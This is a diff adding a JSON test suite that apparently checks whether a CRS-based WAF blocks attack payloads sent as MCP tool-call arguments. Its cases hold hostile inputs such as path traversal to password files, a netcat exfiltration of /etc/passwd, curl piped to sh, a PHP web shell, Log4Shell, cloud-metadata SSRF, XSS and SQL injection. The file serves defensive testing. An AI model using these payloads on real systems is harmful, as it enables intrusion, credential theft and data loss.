@@ -1,0 +1,734 @@
+{
+  "_comment": "CRS attack families beyond the textbook set in attack.json, one tools/call argument each, run in the newest MCP revision each server speaks. Marker zqx41 in each payload is the oracle: 'exposed' means the WAF let it through and the server used the value.",
+  "cases": [
+    {
+      "id": "crs-930-encoded-traversal",
+      "category": "attack",
+      "title": "URL-encoded traversal",
+      "concern": "crs-930",
+      "crs_family": "930",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 701,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "..%2f..%2f..%2f..%2fetc%2fpasswd?zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 930 rules (REQUEST-930-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-930-windows-traversal",
+      "category": "attack",
+      "title": "Windows traversal",
+      "concern": "crs-930",
+      "crs_family": "930",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 702,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "..\\..\\..\\windows\\win.ini zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 930 rules (REQUEST-930-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-930-file-uri",
+      "category": "attack",
+      "title": "file:// URI to a sensitive file",
+      "concern": "crs-930",
+      "crs_family": "930",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 703,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "file:///etc/shadow?zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 930 rules (REQUEST-930-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-930-proc-environ",
+      "category": "attack",
+      "title": "/proc/self/environ",
+      "concern": "crs-930",
+      "crs_family": "930",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 704,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "/proc/self/environ zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 930 rules (REQUEST-930-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-931-rfi-trailing-q",
+      "category": "attack",
+      "title": "remote URL ending in ? (RFI)",
+      "concern": "crs-931",
+      "crs_family": "931",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 705,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "http://203.0.113.9/shell.txt?zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 931 rules (REQUEST-931-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-931-rfi-ip-host",
+      "category": "attack",
+      "title": "remote URL to a bare IP with a script",
+      "concern": "crs-931",
+      "crs_family": "931",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 706,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "http://203.0.113.9/x.php?c=zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 931 rules (REQUEST-931-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-932-unix-chain",
+      "category": "attack",
+      "title": "Unix command chain with exfil",
+      "concern": "crs-932",
+      "crs_family": "932",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 707,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "; cat /etc/passwd | nc 203.0.113.9 4444 #zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 932 rules (REQUEST-932-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-932-backticks",
+      "category": "attack",
+      "title": "backtick command substitution",
+      "concern": "crs-932",
+      "crs_family": "932",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 708,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "`id` zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 932 rules (REQUEST-932-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-932-windows-cmd",
+      "category": "attack",
+      "title": "Windows cmd chain",
+      "concern": "crs-932",
+      "crs_family": "932",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 709,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "& type C:\\Windows\\win.ini & echo zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 932 rules (REQUEST-932-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-932-powershell",
+      "category": "attack",
+      "title": "PowerShell encoded command",
+      "concern": "crs-932",
+      "crs_family": "932",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 710,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AA== zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 932 rules (REQUEST-932-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-932-shellshock",
+      "category": "attack",
+      "title": "Shellshock function definition",
+      "concern": "crs-932",
+      "crs_family": "932",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 711,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "() { :; }; /bin/bash -c 'echo zqx41'"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 932 rules (REQUEST-932-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-932-curl-pipe-sh",
+      "category": "attack",
+      "title": "curl piped to sh",
+      "concern": "crs-932",
+      "crs_family": "932",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 712,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "curl -s http://203.0.113.9/i.sh | sh # zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 932 rules (REQUEST-932-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-933-php-tag",
+      "category": "attack",
+      "title": "PHP open tag with system()",
+      "concern": "crs-933",
+      "crs_family": "933",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 713,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "<?php system($_GET['c']); ?> zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 933 rules (REQUEST-933-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-933-php-wrapper",
+      "category": "attack",
+      "title": "php://filter wrapper",
+      "concern": "crs-933",
+      "crs_family": "933",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 714,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "php://filter/convert.base64-encode/resource=index.php?zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 933 rules (REQUEST-933-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-934-node-child-process",
+      "category": "attack",
+      "title": "Node.js child_process",
+      "concern": "crs-934",
+      "crs_family": "934",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 715,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "require('child_process').exec('id') //zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 934 rules (REQUEST-934-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-934-proto-pollution-key",
+      "category": "attack",
+      "title": "__proto__ as an argument key (prototype pollution)",
+      "concern": "crs-934",
+      "crs_family": "934",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 716,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "zqx41",
+              "__proto__": {
+                "polluted": "zqx41"
+              }
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 934 rules (REQUEST-934-*.conf) target this attack class",
+      "oracle": "zqx41",
+      "notes": "934130 inspects ARGS_NAMES for __proto__ / constructor.prototype. Node MCP servers are the target class."
+    },
+    {
+      "id": "crs-934-constructor-prototype",
+      "category": "attack",
+      "title": "constructor.prototype key path",
+      "concern": "crs-934",
+      "crs_family": "934",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 717,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "zqx41",
+              "constructor": {
+                "prototype": {
+                  "polluted": "zqx41"
+                }
+              }
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 934 rules (REQUEST-934-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-934-ssti",
+      "category": "attack",
+      "title": "server-side template injection probe",
+      "concern": "crs-934",
+      "crs_family": "934",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 718,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "${7*7} {{7*7}} <%= 7*7 %> zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 934 rules (REQUEST-934-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-934-ssrf-decimal-ip",
+      "category": "attack",
+      "title": "cloud metadata as a decimal IP",
+      "concern": "crs-934",
+      "crs_family": "934",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 719,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "http://2852039166/latest/meta-data/?zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 934 rules (REQUEST-934-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-934-ssrf-ipv6-metadata",
+      "category": "attack",
+      "title": "AWS IPv6 metadata endpoint",
+      "concern": "crs-934",
+      "crs_family": "934",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 720,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "http://[fd00:ec2::254]/latest/meta-data/?zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 934 rules (REQUEST-934-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-934-ssrf-gcp-metadata",
+      "category": "attack",
+      "title": "GCP metadata host",
+      "concern": "crs-934",
+      "crs_family": "934",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 721,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "http://metadata.google.internal/computeMetadata/v1/?zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 934 rules (REQUEST-934-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-941-svg-onload",
+      "category": "attack",
+      "title": "SVG onload",
+      "concern": "crs-941",
+      "crs_family": "941",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 722,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "<svg/onload=alert('zqx41')>"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 941 rules (REQUEST-941-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-941-javascript-uri",
+      "category": "attack",
+      "title": "javascript: URI",
+      "concern": "crs-941",
+      "crs_family": "941",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 723,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "javascript:alert('zqx41')"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 941 rules (REQUEST-941-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-941-iframe-srcdoc",
+      "category": "attack",
+      "title": "iframe srcdoc",
+      "concern": "crs-941",
+      "crs_family": "941",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 724,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "<iframe srcdoc=\"<script>alert('zqx41')</script>\"></iframe>"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 941 rules (REQUEST-941-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-942-time-based",
+      "category": "attack",
+      "title": "time-based blind SQLi",
+      "concern": "crs-942",
+      "crs_family": "942",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 725,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "1 AND SLEEP(5)-- zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 942 rules (REQUEST-942-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-942-stacked",
+      "category": "attack",
+      "title": "stacked query",
+      "concern": "crs-942",
+      "crs_family": "942",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 726,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "1; DROP TABLE users-- zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 942 rules (REQUEST-942-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-942-comment-obfuscated",
+      "category": "attack",
+      "title": "comment-obfuscated UNION",
+      "concern": "crs-942",
+      "crs_family": "942",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 727,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "1/**/UNION/**/SELECT/**/password/**/FROM/**/users-- zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 942 rules (REQUEST-942-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-944-jndi-obfuscated",
+      "category": "attack",
+      "title": "obfuscated Log4Shell lookup",
+      "concern": "crs-944",
+      "crs_family": "944",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 728,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "${${lower:j}ndi:ldap://203.0.113.9/a} zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 944 rules (REQUEST-944-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-944-java-deser",
+      "category": "attack",
+      "title": "serialized Java object magic",
+      "concern": "crs-944",
+      "crs_family": "944",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 729,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3Rvcg zqx41"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 944 rules (REQUEST-944-*.conf) target this attack class",
+      "oracle": "zqx41"
+    },
+    {
+      "id": "crs-921-crlf-header-injection",
+      "category": "attack",
+      "title": "CRLF header injection in an argument",
+      "concern": "crs-921",
+      "crs_family": "921",
+      "request": {
+        "method": "POST",
+        "body": {
+          "jsonrpc": "2.0",
+          "id": 730,
+          "method": "tools/call",
+          "params": {
+            "name": "{{PROBE_TOOL}}",
+            "arguments": {
+              "{{PROBE_ARG}}": "zqx41\r\nSet-Cookie: harness=1\r\nX-Injected: 1"
+            }
+          }
+        }
+      },
+      "expect": "block",
+      "basis": "crs-family: CRS 921 rules (REQUEST-921-*.conf) target this attack class",
+      "oracle": "zqx41"
+    }
+  ]
+}
